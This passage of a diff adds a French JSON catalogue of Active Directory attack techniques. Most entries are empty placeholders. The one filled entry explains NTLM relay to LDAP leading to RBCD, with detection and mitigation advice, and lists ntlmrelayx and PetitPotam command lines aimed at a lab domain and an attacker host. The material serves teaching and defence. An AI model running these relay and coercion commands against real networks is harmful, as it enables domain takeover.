+   "niveau": "moyen",
+   "chemin": "adcs/modeles/esc6",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "esc15",
+   "nom": "ESC15",
+   "niveau": "moyen",
+   "chemin": "adcs/modeles/esc15",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "esc8",
+   "nom": "ESC8",
+   "niveau": "fort",
+   "chemin": "adcs/relais/esc8",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "esc11",
+   "nom": "ESC11",
+   "niveau": "moyen",
+   "chemin": "adcs/relais/esc11",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "esc9",
+   "nom": "ESC9",
+   "niveau": "fort",
+   "chemin": "adcs/mapping/esc9",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "esc10",
+   "nom": "ESC10",
+   "niveau": "fort",
+   "chemin": "adcs/mapping/esc10",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "esc16",
+   "nom": "ESC16",
+   "niveau": "fort",
+   "chemin": "adcs/mapping/esc16",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "certifried",
+   "nom": "Certifried",
+   "niveau": "fort",
+   "chemin": "adcs/objets/certifried",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "shadow-credentials",
+   "nom": "Shadow Credentials",
+   "niveau": "fort",
+   "chemin": "adcs/objets/shadow-credentials",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "esc17",
+   "nom": "ESC17",
+   "niveau": "fort",
+   "chemin": "adcs/objets/esc17",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "petitpotam",
+   "nom": "PetitPotam",
+   "niveau": "fort",
+   "chemin": "relay/coercition/petitpotam",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "printerbug",
+   "nom": "PrinterBug",
+   "niveau": "fort",
+   "chemin": "relay/coercition/printerbug",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "dfscoerce-shadowcoerce",
+   "nom": "DFSCoerce & ShadowCoerce",
+   "niveau": "moyen",
+   "chemin": "relay/coercition/dfscoerce-shadowcoerce",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "privexchange",
+   "nom": "PrivExchange",
+   "niveau": "moyen",
+   "chemin": "relay/coercition/privexchange",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "relais-ldap-rbcd",
+   "nom": "Relais NTLM vers LDAP",
+   "niveau": "fort",
+   "chemin": "relay/relais/relais-ldap-rbcd",
+   "pret": true,
+   "accroche": "Pas besoin de casser un hash : on le fait passer ailleurs. On force une machine à s'authentifier chez nous, et on relaie sa négociation NTLM telle quelle vers le LDAP du contrôleur de domaine. La session qui s'ouvre est la sienne — et une machine a le droit d'écrire son propre objet.\n",
+   "diagramme": "/diagrams/relais-ldap-rbcd.html",
+   "titreDiagramme": "Relais NTLM vers LDAP — jusqu'au RBCD",
+   "sections": [
+    {
+     "titre": "Pourquoi ça marche",
+     "texte": "NTLM est un échange en trois messages. Rien n'oblige les trois à passer par la même machine : celui qui se trouve au milieu peut transmettre NEGOTIATE et AUTHENTICATE au serveur de son choix. Le contrôleur de domaine croit parler à SRV02 — et il parle bien à SRV02, par l'intermédiaire de l'attaquant.\n",
+     "points": [
+      "**Prérequis 1** : forcer une machine à s'authentifier (PetitPotam, PrinterBug, DFSCoerce…) sur un hôte de l'attaquant.",
+      "**Prérequis 2** : LDAP **sans signature obligatoire** ni liaison de canal (`LDAP channel binding` non exigé). C'est le défaut avant les mises à jour de 2020-2022 ; Windows Server 2025 impose la signature d'office.",
+      "**Butin** : une session LDAP au nom d'un compte machine. Un compte machine peut écrire `msDS-AllowedToActOnBehalfOfOtherIdentity` sur **son propre** objet : d'où l'écriture du RBCD."
+     ]
+    },
+    {
+     "titre": "Pourquoi pas le mot de passe",
+     "texte": "Le relais ne casse rien. La réponse NTLMv2 contient un hash du CHALLENGE scellé avec la clé du compte : impossible à inverser, mais parfaitement réjouable auprès du bon serveur. C'est toute la différence avec un empoisonnement LLMNR/NBT-NS simple, où l'on ne récolte qu'un hash à casser.\n"
+    },
+    {
+     "titre": "Comment le détecter",
+     "points": [
+      "**4776** (validation d'identifiants NTLM) sur le DC, pour un compte machine, en provenance d'un hôte qui n'est pas cette machine.",
+      "Négociations NTLM vers LDAP sans signature (`LDAP` en clair, port 389) depuis un poste de travail ordinaire.",
+      "**Parade** : exiger la signature LDAP et la liaison de canal LDAP, activer la signature SMB, ETFD (Extended Protection for Authentication) sur les services HTTP, et couper la coercition (arrêter le spooler sur les DC)."
+     ]
+    },
+    {
+     "titre": "Outils",
+     "points": [
+      "`ntlmrelayx.py -t ldap://dc.domaine.lab --delegate-access --no-dump`.",
+      "Côté coercition : `PetitPotam.py -d domaine.lab -u user -p mdp attacker.domaine.lab dc.domaine.lab`, ou `printerbug.py`."
+     ]
+    }
+   ]
+  },
+  {
+   "slug": "webdav-webclient",
+   "nom": "WebDAV & WebClient",
+   "niveau": "fort",
+   "chemin": "relay/relais/webdav-webclient",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "cve-2025-33073",
+   "nom": "CVE-2025-33073",
+   "niveau": "fort",
+   "chemin": "relay/relais/cve-2025-33073",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "drop-the-mic",
+   "nom": "Drop the MIC",
+   "niveau": "moyen",
+   "chemin": "relay/relais/drop-the-mic",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "relais-exchange",
+   "nom": "Relais NTLM vers Exchange",
+   "niveau": "moyen",
+   "chemin": "relay/relais/relais-exchange",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "empoisonnement-llmnr",
+   "nom": "LLMNR, NBT-NS & mDNS",
+   "niveau": "fort",
+   "chemin": "reseau/noms/empoisonnement-llmnr",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "mitm6",
+   "nom": "mitm6",
+   "niveau": "fort",
+   "chemin": "reseau/noms/mitm6",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "adidns",
+   "nom": "ADIDNS",
+   "niveau": "moyen",
+   "chemin": "reseau/dns/adidns",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "wpad",
+   "nom": "WPAD",
+   "niveau": "moyen",
+   "chemin": "reseau/dns/wpad",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "dcsync",
+   "nom": "DCSync",
+   "niveau": "fort",
+   "chemin": "credentials/replication/dcsync",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "ntdsdit",
+   "nom": "Extraction de ntds.dit",
+   "niveau": "moyen",
+   "chemin": "credentials/replication/ntdsdit",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "gpp-cpassword",
+   "nom": "GPP cpassword",
+   "niveau": "fort",
+   "chemin": "credentials/secrets/gpp-cpassword",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "laps",
+   "nom": "LAPS",
+   "niveau": "fort",
+   "chemin": "credentials/secrets/laps",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "gmsa",
+   "nom": "gMSA",
+   "niveau": "fort",
+   "chemin": "credentials/secrets/gmsa",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "lsass",
+   "nom": "Dump de LSASS",
+   "niveau": "moyen",
+   "chemin": "credentials/poste/lsass",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "token-impersonation",
+   "nom": "Impersonation de token",
+   "niveau": "moyen",
+   "chemin": "credentials/poste/token-impersonation",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "ticket-export",
+   "nom": "Export de tickets Kerberos",
+   "niveau": "moyen",
+   "chemin": "credentials/poste/ticket-export",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "password-spraying",
+   "nom": "Password spraying",
+   "niveau": "moyen",
+   "chemin": "credentials/poste/password-spraying",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "genericall-groupe",
+   "nom": "GenericAll sur un groupe",
+   "niveau": "fort",
+   "chemin": "acl/droits/genericall-groupe",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "droits-ordinateur",
+   "nom": "Droits d'écriture sur un ordinateur",
+   "niveau": "fort",
+   "chemin": "acl/droits/droits-ordinateur",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "writeowner-writedacl",
+   "nom": "WriteOwner puis WriteDACL",
+   "niveau": "fort",
+   "chemin": "acl/droits/writeowner-writedacl",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "genericall-utilisateur",
+   "nom": "GenericAll sur un utilisateur",
+   "niveau": "moyen",
+   "chemin": "acl/droits/genericall-utilisateur",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "exchange-windows-permissions",
+   "nom": "Exchange Windows Permissions",
+   "niveau": "fort",
+   "chemin": "acl/groupes/exchange-windows-permissions",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "badsuccessor",
+   "nom": "BadSuccessor",
+   "niveau": "fort",
+   "chemin": "acl/groupes/badsuccessor",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "gpo-abuse",
+   "nom": "GPO détournée",
+   "niveau": "fort",
+   "chemin": "acl/gpo/gpo-abuse",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "extrasid",
+   "nom": "ExtraSID (enfant vers parent)",
+   "niveau": "fort",
+   "chemin": "confiances/extrasid",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "trust-ticket",
+   "nom": "Trust Ticket",
+   "niveau": "fort",
+   "chemin": "confiances/trust-ticket",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "proxylogon",
+   "nom": "ProxyLogon",
+   "niveau": "fort",
+   "chemin": "exchange/proxylogon",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "proxyshell",
+   "nom": "ProxyShell",
+   "niveau": "fort",
+   "chemin": "exchange/proxyshell",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "sccm-pxe",
+   "nom": "PXE — secrets dans les images",
+   "niveau": "fort",
+   "chemin": "ecosysteme/sccm/sccm-pxe",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "sccm-client-push",
+   "nom": "Client push install",
+   "niveau": "fort",
+   "chemin": "ecosysteme/sccm/sccm-client-push",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "sccm-naa",
+   "nom": "NAA et secrets de stratégie",
+   "niveau": "moyen",
+   "chemin": "ecosysteme/sccm/sccm-naa",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "sauvegardes-ntds",
+   "nom": "Restaurer la base AD",
+   "niveau": "fort",
+   "chemin": "ecosysteme/sauvegardes/sauvegardes-ntds",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "mssql-liens",
+   "nom": "MSSQL — liens de confiance",
+   "niveau": "fort",
+   "chemin": "ecosysteme/bdd/mssql-liens",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "wsus",
+   "nom": "WSUS",
+   "niveau": "moyen",
+   "chemin": "ecosysteme/maj/wsus",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "pass-the-hash",
+   "nom": "Pass-the-Hash",
+   "niveau": "fort",
+   "chemin": "lateral/pass-the-hash",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "pass-the-ticket",
+   "nom": "Pass-the-Ticket",
+   "niveau": "fort",
+   "chemin": "lateral/pass-the-ticket",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "pass-the-certificate",
+   "nom": "Pass-the-Certificate",
+   "niveau": "fort",
+   "chemin": "lateral/pass-the-certificate",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "execution-distante",
+   "nom": "Exécution distante",
+   "niveau": "fort",
+   "chemin": "lateral/execution-distante",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "potato",
+   "nom": "Potato",
+   "niveau": "fort",
+   "chemin": "local/potato",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "privileges",
+   "nom": "Privilèges abusables",
+   "niveau": "fort",
+   "chemin": "local/privileges",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "groupes-integres",
+   "nom": "Groupes intégrés",
+   "niveau": "fort",
+   "chemin": "local/groupes-integres",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "printnightmare",
+   "nom": "PrintNightmare",
+   "niveau": "fort",
+   "chemin": "local/printnightmare",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "uac-bypass",
+   "nom": "Contournement d'UAC",
+   "niveau": "moyen",
+   "chemin": "local/uac-bypass",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "skeleton-key",
+   "nom": "Skeleton Key",
+   "niveau": "fort",
+   "chemin": "persistence/skeleton-key",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "dcshadow",
+   "nom": "DCShadow",
+   "niveau": "fort",
+   "chemin": "persistence/dcshadow",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "adminsdholder",
+   "nom": "AdminSDHolder",
+   "niveau": "fort",
+   "chemin": "persistence/adminsdholder",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "sid-history",
+   "nom": "SID History",
+   "niveau": "fort",
+   "chemin": "persistence/sid-history",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "krbtgt-double-reset",
+   "nom": "krbtgt : réinitialiser deux fois",
+   "niveau": "fort",
+   "chemin": "persistence/krbtgt-double-reset",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "adsync",
+   "nom": "Compte de synchronisation",
+   "niveau": "fort",
+   "chemin": "hybride/connect/adsync",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "syncvalence",
+   "nom": "Syncvalence",
+   "niveau": "fort",
+   "chemin": "hybride/connect/syncvalence",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "seamless-sso",
+   "nom": "Seamless SSO",
+   "niveau": "fort",
+   "chemin": "hybride/connect/seamless-sso",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "cloud-kerberos-trust",
+   "nom": "Cloud Kerberos trust",
+   "niveau": "fort",
+   "chemin": "hybride/cloud/cloud-kerberos-trust",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "prt-theft",
+   "nom": "Vol de PRT",
+   "niveau": "fort",
+   "chemin": "hybride/cloud/prt-theft",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "adfs-golden",
+   "nom": "Golden Federation",
+   "niveau": "fort",
+   "chemin": "hybride/adfs/adfs-golden",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  }
+ ]
+}
